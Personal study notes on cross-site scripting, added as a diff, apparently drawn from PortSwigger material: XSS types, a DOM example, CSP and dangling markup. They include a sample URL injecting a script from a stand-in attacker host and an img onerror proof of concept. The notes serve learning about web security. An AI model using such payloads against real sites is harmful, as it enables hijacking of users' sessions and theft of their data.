@@ -1,0 +1,52 @@
+Cross-Site Scripting (XSS)
+
+Cross-site scripting (also known as XSS) is a web security vulnerability that allows an attacker to compromise the interactions that users have with a vulnerable application. It allows an attacker to circumvent the same origin policy, which is designed to segregate different websites from each other. Cross-site scripting vulnerabilities normally allow an attacker to masquerade as a victim user, to carry out any actions that the user is able to perform, and to access any of the user's data. If the victim user has privileged access within the application, then the attacker might be able to gain full control over all of the application's functionality and data.
+
+circumvents the same-origin policy
+
+example:
+  https://example.com/comment?message=<script src=https://evil-example.net/badscript.js></script>
+
+alert() function
+print() function, chrome browsers cross-origin iframes prevent alert()
+
+3 Main types of XSS
+  Reflected XSS - comes from the HTTP request
+  Stored XSS - where the malicious script comes from the websites database
+  DOM-based XSS - the vulnerability exists in client-side code rather than server-side code
+
+XSS
+  example
+    if a browser shows 
+      https://example.com/status?message=All+is+well
+    the code is most likely
+      <p>Status: All is well</p>
+DOME-XSS
+
+  JavaScript example
+    var search = document.getElementById('search').value;
+    var results = document.getElementById('results');
+    results.innerHTML = 'You searched for: ' + search;
+  PoC
+    You searched for: <img src=1 onerror='/* Bad stuff here... */'>
+
+
+What can XSS be used for?
+An attacker who exploits a cross-site scripting vulnerability is typically able to:
+
+Impersonate or masquerade as the victim user.
+Carry out any action that the user is able to perform.
+Read any data that the user is able to access.
+Capture the user's login credentials.
+Perform virtual defacement of the web site.
+Inject trojan functionality into the web site.
+
+
+Content security policy (CSP) is a browser mechanism that aims to mitigate the impact of cross-site scripting and some other vulnerabilities. If an application that employs CSP contains XSS-like behavior, then the CSP might hinder or prevent exploitation of the vulnerability. Often, the CSP can be circumvented to enable exploitation of the underlying vulnerability.
+
+https://portswigger.net/web-security/cross-site-scripting/content-security-policy
+
+Dangling markup injection
+Dangling markup injection is a technique that can be used to capture data cross-domain in situations where a full cross-site scripting exploit is not possible, due to input filters or other defenses. It can often be exploited to capture sensitive information that is visible to other users, including CSRF tokens that can be used to perform unauthorized actions on behalf of the user.
+
+https://portswigger.net/web-security/cross-site-scripting/dangling-markup
